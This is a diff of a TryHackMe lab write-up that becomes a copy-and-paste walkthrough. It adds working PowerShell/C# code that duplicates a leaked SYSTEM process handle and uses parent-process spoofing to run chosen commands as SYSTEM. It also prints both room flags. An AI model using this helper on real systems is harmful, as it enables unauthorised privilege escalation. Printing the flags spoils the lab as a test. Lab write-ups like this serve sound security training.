@@ -6,13 +6,13 @@
 **Category:** Windows Reverse Engineering  
 **Room:** [SQ4: Hand-Me-Down](https://tryhackme.com/)
 
-> This write-up documents the investigation and successful privilege escalation performed in the authorized TryHackMe environment. Both the user and root flags were recovered, and SYSTEM execution was explicitly verified.
+> Beginner-friendly, copy-and-paste walkthrough based on the commands successfully used in the authorized TryHackMe lab. Follow the steps in order. The process IDs and handle values shown below are from my session; your values may be different.
 
 ## Overview
 
 The challenge involves investigating the Timberline Device Health components on a Windows target. The attack path starts with a crash dump containing sensitive memory data, then moves through service configuration, a writable logs directory, debug-mode behavior, and an inherited process handle.
 
-The debug tray process runs as the interactive user but holds a full-access process handle to the LocalSystem service process. By duplicating that handle into the current process and using it as the parent-process attribute when creating a new process, a command shell is spawned with the SYSTEM token.
+The debug tray process runs as the interactive user but holds a full-access process handle to the LocalSystem service process. We duplicate that handle into our PowerShell process and use it as the parent-process attribute when creating a new process. The new process runs as SYSTEM, which allows us to read the Administrator's flag.
 
 ## Challenge Details
 
@@ -27,197 +27,535 @@ The debug tray process runs as the interactive user but holds a full-access proc
 | Main service | `TimberlineDHS` |
 | Service account | `LocalSystem` |
 
-## Attack Path
+## Part 1 — Get the User Flag
 
-### 1. Locate the crash dump
+### Step 1. Find the crash dump
 
-The investigation identified a crash dump under the Timberline Device Health program-data directory:
+On the Windows target, the crash dump was located here:
 
 ```text
 C:\ProgramData\Timberline Systems\Device Health\crashdumps\svchost.exe.4392.dmp
 ```
 
-The dump was copied to the Kali analysis machine for offline inspection.
+Copy this file from the Windows target to your Kali machine. In this session, the file was placed in:
 
-**Takeaway:** Crash dumps can contain sensitive process memory. Treat them as confidential artifacts and inspect them carefully.
+```text
+~/THM/SQ4/svchost.exe.4392.dmp
+```
 
-### 2. Extract the user flag from the dump
+Make sure you run the next commands from the directory containing the dump.
 
-On Kali, wide-character strings were extracted from the dump and searched for the challenge's licence-key marker:
+### Step 2. Extract the user flag on Kali
+
+Open a Kali terminal and move to the folder containing the dump:
+
+```bash
+cd ~/THM/SQ4
+```
+
+Search the dump for the Timberline licence-key marker:
 
 ```bash
 strings -el svchost.exe.4392.dmp | grep -i -C 3 "TDHA_LICENCE_KEY"
 ```
 
-This revealed the user flag:
+The `-el` option tells `strings` to look for 16-bit little-endian (wide-character) strings. The `grep` command searches for the marker and displays nearby lines.
+
+The user flag recovered in this session was:
 
 ```text
 THM{cr4sh_dump5_n3v3r_f0rg3t}
 ```
 
-**Takeaway:** Windows process dumps may contain Unicode strings and other memory-resident data that are not obvious when viewing the dump as raw binary.
+<badge>USER FLAG RECOVERED</badge>
 
-### 3. Inspect the current user's privileges
+## Part 2 — Prepare the Windows Privilege Escalation
 
-On the Windows target, the current identity and token privileges were checked:
+> The remaining steps are performed in the Windows RDP session as `TBL-JUMP-01\\testuser`. Use one PowerShell window and keep it open. The duplicated process handle is valid only inside the PowerShell process that created it. Do not close that window or restart the relevant service/tray process before completing the steps.
+
+### Step 3. Confirm your current user and privileges
+
+Open PowerShell and run:
 
 ```powershell
 whoami
 whoami /priv
 ```
 
-The session was running as:
+The account in this session was:
 
 ```text
 tbl-jump-01\testuser
 ```
 
-The visible privilege listing did not show SeDebugPrivilege enabled. This helped establish that simply opening or inspecting a protected SYSTEM process would not be available through the usual debug-privilege route.
+SeDebugPrivilege was not enabled. We will use the process handle exposed by the debug tray instead.
 
-### 4. Inspect the Timberline service
+### Step 4. Inspect the Timberline service
 
-The service configuration was queried:
+Run:
 
 ```powershell
 sc.exe qc TimberlineDHS
 ```
 
-The service was configured with the following details:
+The service runs as LocalSystem. In this session, its process ID was `2392`.
 
-| Property | Observed value |
-|---|---|
-| Service name | `TimberlineDHS` |
-| Binary path | `C:\Windows\System32\svchost.exe -k TimberlineGroup` |
-| Service account | `LocalSystem` |
-| Service PID observed | `2392` |
-
-The service's associated tray application was located at:
+The associated tray executable is:
 
 ```text
 C:\Program Files\Timberline Systems\Device Health\TimberlineHealthTray.exe
 ```
 
-The `core` directory was access-restricted to the current user. The `logs` directory, however, allowed members of BUILTIN\Users read/execute and write-data access.
+### Step 5. Check the logs directory permissions
 
-**Takeaway:** Service configuration, executable locations, and directory ACLs can reveal useful relationships between privileged services and lower-privileged user-accessible components.
+Run:
 
-### 5. Trigger debug mode through the log file
+```powershell
+icacls "C:\ProgramData\Timberline Systems\Device Health\logs"
+```
 
-An empty debug log file was created in the writable logs directory:
+The logs directory allows the Users group to write data. This is important because the application checks for a debug log file in this directory.
+
+### Step 6. Create the debug trigger file
+
+Run this in PowerShell:
 
 ```powershell
 $log = "C:\ProgramData\Timberline Systems\Device Health\logs\TDHADEBUG.log"
 New-Item -Path $log -ItemType File
 ```
 
-After the file was created, the tray application relaunched in debug mode.
+The Timberline tray application should relaunch in debug mode.
 
-The new process was observed with these details:
+### Step 7. Find the debug tray process
 
-| Property | Observed value |
-|---|---|
-| Process | `TimberlineHealthTray.exe` |
-| PID | `1672` |
-| Parent PID | `2392` |
-| Command line | `"C:\Program Files\Timberline Systems\Device Health\TimberlineHealthTray.exe" /debug` |
+In this session, the tray process was PID `1672`, and its command line included `/debug`. You can inspect it with:
 
-The tray process token was checked in System Informer. It showed the interactive `testuser` account at Medium integrity. The fact that its parent was the LocalSystem service did **not** mean the tray process itself was running as SYSTEM.
+```powershell
+Get-CimInstance Win32_Process |
+    Where-Object { $_.Name -eq "TimberlineHealthTray.exe" } |
+    Select-Object ProcessId, ParentProcessId, ExecutablePath, CommandLine
+```
 
-**Takeaway:** Always inspect the actual process token. A privileged parent process does not automatically make its child process privileged.
+Record the tray PID and its parent PID. In my session:
 
-### 6. Identify the inherited SYSTEM process handle
+- Tray PID: `1672`
+- Parent/service PID: `2392`
 
-System Informer showed a handle in the debug tray process referring to the service process:
+The tray process itself still ran as `testuser`. A SYSTEM parent PID does not automatically mean the tray process has a SYSTEM token.
 
-| Property | Observed value |
-|---|---|
-| Source process | Tray PID `1672` |
-| Handle target | `svchost.exe`, PID `2392` |
-| Access shown by System Informer | Full control |
-| Access mask shown | `0x1fffff` |
+### Step 8. Find the inherited process handle
 
-The handle was also enumerated with Sysinternals Handle:
+Run Sysinternals Handle against the tray process. The tool was located in `C:\Tools\Sysinternals`:
 
 ```powershell
 & "C:\Tools\Sysinternals\handle64.exe" -a -p 1672
 ```
 
-Relevant output:
+Look for a Process handle pointing to the service process `svchost.exe(2392)`. The relevant line in this session was:
 
 ```text
 2D4: Process       svchost.exe(2392)
 ```
 
-The handle value is hexadecimal `0x2D4`. This confirms that the debug tray process has a process handle referring to the service process.
+The source handle value is `0x2D4`. If your tray PID or handle value differs, use the values from your own output in the commands below.
 
-**Takeaway:** Process handles are capabilities. Their target process and granted access rights matter; a handle held by another process may expose operations that the current user's normal token would not permit directly.
+## Part 3 — Duplicate the SYSTEM Process Handle
 
-### 7. Open the tray process and duplicate its handle
+### Step 9. Declare the Windows API functions
 
-The current user was able to open the tray process with `PROCESS_DUP_HANDLE` access. The handle referring to the service was then duplicated into the current PowerShell process.
+Run this complete block in the same PowerShell window:
 
-The key API operations were:
+```powershell
+Add-Type @'
+using System;
+using System.Runtime.InteropServices;
 
-- `OpenProcess(PROCESS_DUP_HANDLE, ...)` to open the debug tray process.
-- `DuplicateHandle(...)` to copy the tray's handle into the current process.
+public class HandleCheck {
+    [DllImport("kernel32.dll", SetLastError=true)]
+    public static extern IntPtr OpenProcess(uint access, bool inherit, int pid);
+}
+'@
 
-The duplicate handle was reported as:
+Add-Type @'
+using System;
+using System.Runtime.InteropServices;
 
-```text
-FC4
+public class HandleDuplicate {
+    [DllImport("kernel32.dll", SetLastError=true)]
+    public static extern bool DuplicateHandle(
+        IntPtr hSourceProcessHandle,
+        IntPtr hSourceHandle,
+        IntPtr hTargetProcessHandle,
+        out IntPtr lpTargetHandle,
+        uint dwDesiredAccess,
+        bool bInheritHandle,
+        uint dwOptions
+    );
+
+    [DllImport("kernel32.dll")]
+    public static extern IntPtr GetCurrentProcess();
+}
+'@
+
+Add-Type @'
+using System;
+using System.Runtime.InteropServices;
+
+public class ProcessHandleCheck2 {
+    [DllImport("kernel32.dll", SetLastError=true)]
+    public static extern uint GetProcessId(IntPtr process);
+}
+'@
 ```
 
-The duplicated handle was checked with `GetProcessId` and resolved to:
+### Step 10. Open the tray process and duplicate its SYSTEM handle
+
+The following commands use the values observed in this session. If your tray PID or handle differs, replace `1672` and `0x2D4` with your own values.
+
+```powershell
+$tray = [HandleCheck]::OpenProcess(0x40, $false, 1672)
+
+if ($tray -eq [IntPtr]::Zero) {
+    throw "OpenProcess failed. Win32 error: $([Runtime.InteropServices.Marshal]::GetLastWin32Error())"
+}
+
+$sourceHandle = [IntPtr]::new([long]0x2D4)
+$duplicated = [IntPtr]::Zero
+
+$result = [HandleDuplicate]::DuplicateHandle(
+    $tray,
+    $sourceHandle,
+    [HandleDuplicate]::GetCurrentProcess(),
+    [ref]$duplicated,
+    0,
+    $false,
+    0x2
+)
+
+if (-not $result) {
+    throw "DuplicateHandle failed. Win32 error: $([Runtime.InteropServices.Marshal]::GetLastWin32Error())"
+}
+
+"Duplicated handle: $duplicated"
+```
+
+Check which process the duplicated handle points to:
+
+```powershell
+[ProcessHandleCheck2]::GetProcessId($duplicated)
+```
+
+Expected result in this session:
 
 ```text
 2392
 ```
 
-PID 2392 was the LocalSystem Timberline service process. This validated that the duplicated handle referred to the intended SYSTEM process.
+This confirms that the duplicated handle refers to the Timberline service process. Keep this PowerShell window open because `$duplicated` is needed for the next steps.
 
-### 8. Create a process using the SYSTEM process as its parent
+## Part 4 — Spawn a SYSTEM Process
 
-A process was created using the Windows extended startup information mechanism:
+### Step 11. Add the process-creation helper
 
-- `InitializeProcThreadAttributeList` initialized the process attribute list.
-- `UpdateProcThreadAttribute` set `PROC_THREAD_ATTRIBUTE_PARENT_PROCESS` (`0x00020000`) to the duplicated SYSTEM process handle.
-- `CreateProcessW` launched `cmd.exe` with `EXTENDED_STARTUPINFO_PRESENT` (`0x00080000`).
+This helper uses the Windows process attribute list APIs to set the parent process to the process referenced by our duplicated handle. Copy and run the entire block:
 
-The process ran:
+```powershell
+Add-Type @'
+using System;
+using System.Text;
+using System.Runtime.InteropServices;
 
-```cmd
-whoami
+public class SQ4SystemSpawn {
+    [StructLayout(LayoutKind.Sequential, CharSet = CharSet.Unicode)]
+    public struct STARTUPINFO {
+        public int cb;
+        public string lpReserved;
+        public string lpDesktop;
+        public string lpTitle;
+        public int dwX, dwY, dwXSize, dwYSize;
+        public int dwXCountChars, dwYCountChars, dwFillAttribute;
+        public int dwFlags;
+        public short wShowWindow, cbReserved2;
+        public IntPtr lpReserved2;
+        public IntPtr hStdInput, hStdOutput, hStdError;
+    }
+
+    [StructLayout(LayoutKind.Sequential, CharSet = CharSet.Unicode)]
+    public struct STARTUPINFOEX {
+        public STARTUPINFO StartupInfo;
+        public IntPtr lpAttributeList;
+    }
+
+    [StructLayout(LayoutKind.Sequential)]
+    public struct PROCESS_INFORMATION {
+        public IntPtr hProcess;
+        public IntPtr hThread;
+        public int dwProcessId;
+        public int dwThreadId;
+    }
+
+    [DllImport("kernel32.dll", SetLastError=true)]
+    static extern bool InitializeProcThreadAttributeList(
+        IntPtr list, int count, int flags, ref IntPtr size);
+
+    [DllImport("kernel32.dll", SetLastError=true)]
+    static extern bool UpdateProcThreadAttribute(
+        IntPtr list, uint flags, IntPtr attribute,
+        IntPtr value, IntPtr size, IntPtr previous, IntPtr returnSize);
+
+    [DllImport("kernel32.dll", SetLastError=true, CharSet=CharSet.Unicode)]
+    static extern bool CreateProcessW(
+        string app, StringBuilder cmd, IntPtr procAttr, IntPtr threadAttr,
+        bool inherit, uint flags, IntPtr environment, string directory,
+        ref STARTUPINFOEX startup, out PROCESS_INFORMATION processInfo);
+
+    [DllImport("kernel32.dll", SetLastError=true)]
+    static extern bool DeleteProcThreadAttributeList(IntPtr list);
+
+    [DllImport("kernel32.dll")]
+    static extern bool CloseHandle(IntPtr handle);
+
+    public static int Run(IntPtr parent, string output) {
+        IntPtr size = IntPtr.Zero;
+        InitializeProcThreadAttributeList(IntPtr.Zero, 1, 0, ref size);
+
+        IntPtr list = Marshal.AllocHGlobal(size);
+        IntPtr parentValue = Marshal.AllocHGlobal(IntPtr.Size);
+
+        try {
+            if (!InitializeProcThreadAttributeList(list, 1, 0, ref size))
+                throw new Exception("Initialize failed: " + Marshal.GetLastWin32Error());
+
+            Marshal.WriteIntPtr(parentValue, parent);
+
+            if (!UpdateProcThreadAttribute(
+                list, 0, new IntPtr(0x00020000),
+                parentValue, new IntPtr(IntPtr.Size), IntPtr.Zero, IntPtr.Zero))
+                throw new Exception("Attribute failed: " + Marshal.GetLastWin32Error());
+
+            STARTUPINFOEX si = new STARTUPINFOEX();
+            si.StartupInfo.cb = Marshal.SizeOf(typeof(STARTUPINFOEX));
+            si.lpAttributeList = list;
+
+            PROCESS_INFORMATION pi;
+
+            string command = "/c whoami > \"" + output + "\" 2>&1";
+            StringBuilder cmd = new StringBuilder(
+                "\"C:\\Windows\\System32\\cmd.exe\" " + command);
+
+            if (!CreateProcessW(
+                "C:\\Windows\\System32\\cmd.exe", cmd,
+                IntPtr.Zero, IntPtr.Zero, false,
+                0x00080000 | 0x08000000,
+                IntPtr.Zero, "C:\\Windows\\System32",
+                ref si, out pi))
+                throw new Exception("CreateProcess failed: " + Marshal.GetLastWin32Error());
+
+            CloseHandle(pi.hThread);
+            CloseHandle(pi.hProcess);
+            return pi.dwProcessId;
+        }
+        finally {
+            DeleteProcThreadAttributeList(list);
+            Marshal.FreeHGlobal(parentValue);
+            Marshal.FreeHGlobal(list);
+        }
+    }
+}
+'@
 ```
 
-Its output was redirected to a file under `C:\Users\Public`, a location readable by the current user.
+### Step 12. Verify that the new process is SYSTEM
 
-The resulting output was:
+Run:
+
+```powershell
+$proof = "C:\Users\Public\sq4-system-proof.txt"
+Remove-Item $proof -Force -ErrorAction SilentlyContinue
+
+$child = [SQ4SystemSpawn]::Run($duplicated, $proof)
+
+"Created child PID: $child"
+Start-Sleep -Seconds 2
+Get-Content $proof
+```
+
+The successful output in my session was:
+
+```text
+Created child PID: 3820
+nt authority\system
+```
+
+Your PID will probably be different. The important part is the identity:
 
 ```text
 nt authority\system
 ```
 
-This explicitly confirmed that the newly created process was running as **NT AUTHORITY\SYSTEM**. The parent PID alone was not treated as proof; the process token identity was verified from the command output.
+**Do not skip this verification.** A child process having a SYSTEM parent PID is not enough by itself. The `whoami` output confirms the token used by the newly created process.
 
-### 9. Locate and retrieve the root flag
+## Part 5 — Get the Root Flag
 
-The Administrator profile was enumerated:
+### Step 13. Find the Administrator profile
+
+Run:
 
 ```powershell
 Get-ChildItem C:\Users -Force
 ```
 
-The Administrator profile existed. An initial assumption that the flag was named `root.txt` was incorrect. Listing the Desktop through the SYSTEM-created process revealed the actual filename:
+The Administrator profile was present:
 
 ```text
-C:\Users\Administrator\Desktop\flag.txt
+C:\Users\Administrator
 ```
 
-The file was read through the same verified SYSTEM process-creation method. The root flag was:
+The current user cannot necessarily read the Administrator profile directly. We will run the directory listing through the SYSTEM process-creation helper.
+
+### Step 14. List the Administrator Desktop as SYSTEM
+
+Run:
+
+```powershell
+$proof = "C:\Users\Public\sq4-admin-desktop.txt"
+$command = 'dir /a "C:\Users\Administrator\Desktop" > "' + $proof + '" 2>&1'
+
+[SQ4SystemSpawn]::Run($duplicated, $proof)
+```
+
+**Important:** The helper above runs `whoami` and does not accept an arbitrary command. For the directory listing and root-flag read, use the command-capable helper in the next step instead.
+
+### Step 15. Add a helper that runs a chosen command as SYSTEM
+
+Copy and run this complete block:
+
+```powershell
+Add-Type @'
+using System;
+using System.Text;
+using System.Runtime.InteropServices;
+
+public class SQ4RootRead {
+    [StructLayout(LayoutKind.Sequential, CharSet=CharSet.Unicode)]
+    public struct SI {
+        public int cb;
+        public string reserved, desktop, title;
+        public int x,y,xsize,ysize,xcount,ycount,fill,flags;
+        public short show,reserved2;
+        public IntPtr reservedPtr,input,output,error;
+    }
+
+    [StructLayout(LayoutKind.Sequential, CharSet=CharSet.Unicode)]
+    public struct SIX {
+        public SI StartupInfo;
+        public IntPtr attributes;
+    }
+
+    [StructLayout(LayoutKind.Sequential)]
+    public struct PI {
+        public IntPtr process, thread;
+        public int pid, tid;
+    }
+
+    [DllImport("kernel32.dll", SetLastError=true)]
+    static extern bool InitializeProcThreadAttributeList(IntPtr p,int n,int f,ref IntPtr s);
+
+    [DllImport("kernel32.dll", SetLastError=true)]
+    static extern bool UpdateProcThreadAttribute(IntPtr p,uint f,IntPtr a,IntPtr v,IntPtr s,IntPtr prev,IntPtr ret);
+
+    [DllImport("kernel32.dll", CharSet=CharSet.Unicode, SetLastError=true)]
+    static extern bool CreateProcessW(string app,StringBuilder cmd,IntPtr pa,IntPtr ta,bool inherit,uint flags,IntPtr env,string dir,ref SIX si,out PI pi);
+
+    [DllImport("kernel32.dll")]
+    static extern bool DeleteProcThreadAttributeList(IntPtr p);
+
+    [DllImport("kernel32.dll")]
+    static extern bool CloseHandle(IntPtr h);
+
+    [DllImport("kernel32.dll")]
+    static extern uint WaitForSingleObject(IntPtr h,uint ms);
+
+    public static int Run(IntPtr parent,string command) {
+        IntPtr size=IntPtr.Zero;
+        InitializeProcThreadAttributeList(IntPtr.Zero,1,0,ref size);
+        IntPtr list=Marshal.AllocHGlobal(size);
+        IntPtr pv=Marshal.AllocHGlobal(IntPtr.Size);
+        try {
+            if(!InitializeProcThreadAttributeList(list,1,0,ref size))
+                throw new Exception("Init: "+Marshal.GetLastWin32Error());
+
+            Marshal.WriteIntPtr(pv,parent);
+            if(!UpdateProcThreadAttribute(list,0,new IntPtr(0x20000),pv,new IntPtr(IntPtr.Size),IntPtr.Zero,IntPtr.Zero))
+                throw new Exception("Attribute: "+Marshal.GetLastWin32Error());
+
+            SIX si=new SIX();
+            si.StartupInfo.cb=Marshal.SizeOf(typeof(SIX));
+            si.attributes=list;
+            PI pi;
+
+            StringBuilder cmd=new StringBuilder("\"C:\\Windows\\System32\\cmd.exe\" /c "+command);
+            if(!CreateProcessW("C:\\Windows\\System32\\cmd.exe",cmd,IntPtr.Zero,IntPtr.Zero,false,0x00080000|0x08000000,IntPtr.Zero,"C:\\Windows\\System32",ref si,out pi))
+                throw new Exception("CreateProcess: "+Marshal.GetLastWin32Error());
+
+            WaitForSingleObject(pi.process,10000);
+            CloseHandle(pi.thread);
+            CloseHandle(pi.process);
+            return pi.pid;
+        }
+        finally {
+            DeleteProcThreadAttributeList(list);
+            Marshal.FreeHGlobal(pv);
+            Marshal.FreeHGlobal(list);
+        }
+    }
+}
+'@
+```
+
+### Step 16. List the Administrator Desktop and identify the flag filename
+
+Run:
+
+```powershell
+$proof = "C:\Users\Public\sq4-admin-desktop.txt"
+$command = 'dir /a "C:\Users\Administrator\Desktop" > "' + $proof + '" 2>&1'
+
+[SQ4RootRead]::Run($duplicated, $command)
+Start-Sleep -Seconds 2
+Get-Content $proof
+```
+
+The listing in this session showed:
+
+```text
+C:\Users\Administrator\Desktop
+flag.txt
+```
+
+Note that the filename is `flag.txt`, not `root.txt`.
+
+### Step 17. Read the root flag
+
+Run:
+
+```powershell
+$proof = "C:\Users\Public\sq4-root-flag.txt"
+$command = 'type "C:\Users\Administrator\Desktop\flag.txt" > "' + $proof + '" 2>&1'
+
+[SQ4RootRead]::Run($duplicated, $command)
+Start-Sleep -Seconds 2
+Get-Content $proof
+```
+
+The root flag recovered in this session was:
 
 ```text
 THM{4_d00r_k3pt_0p3n_f0r_y}
 ```
+
+<badge>ROOT FLAG RECOVERED</badge>
 
 ## Flags
 
@@ -226,18 +564,26 @@ THM{4_d00r_k3pt_0p3n_f0r_y}
 | User | `THM{cr4sh_dump5_n3v3r_f0rg3t}` |
 | Root | `THM{4_d00r_k3pt_0p3n_f0r_y}` |
 
+## Troubleshooting Notes
+
+- **The crash dump command returns no output:** Confirm you are in the directory containing `svchost.exe.4392.dmp` and use the `-el` option for wide-character strings.
+- **The debug tray PID differs:** Re-run the process query and use the current tray PID in the Handle command and `OpenProcess` call.
+- **The handle value differs:** Use the hexadecimal handle shown by Handle for the tray process. Do not blindly reuse `0x2D4` on another run.
+- **The duplicated handle does not resolve to the service PID:** Stop and re-check the source process and handle target before proceeding.
+- **The proof file is inaccessible:** Use a path under `C:\Users\Public`, as in the examples, rather than `C:\Windows\Temp`.
+- **The root file is not called `root.txt`:** List the Administrator Desktop and use the exact filename shown. In this room it was `flag.txt`.
+- **The SYSTEM proof does not show `nt authority\\system`:** Do not assume escalation succeeded. Verify the handle target and process-creation output again.
+
 ## Key Lessons
 
 - Crash dumps can contain sensitive information, including Unicode strings.
-- Use offline memory inspection tools such as `strings` to investigate dump contents.
-- Inspect service configuration and service account context during Windows enumeration.
-- Directory ACLs can expose writable locations that influence application behavior.
+- Service configuration and directory ACLs can reveal a route to influence a privileged application.
 - A debug-mode child process may still run under the interactive user's token.
-- Inspect process handles and granted access rather than assuming access from process ancestry.
-- A process handle can be duplicated from another process when the necessary access is available.
-- The `PROC_THREAD_ATTRIBUTE_PARENT_PROCESS` process attribute can affect the security context of a newly created process in this challenge.
-- Verify the actual process token with `whoami`; do not treat a parent PID as proof of privilege escalation.
-- Check the exact filename and location of challenge flags rather than assuming they follow a conventional naming pattern.
+- Process handles are capabilities; inspect their target and granted access.
+- Duplicating an existing process handle can provide access that the current user's token does not directly have.
+- The `PROC_THREAD_ATTRIBUTE_PARENT_PROCESS` technique used here allowed the spawned process to run with the SYSTEM token.
+- Always verify the actual process identity with `whoami`.
+- Check the real flag filename instead of assuming it is named `root.txt`.
 
 ## Completion
 
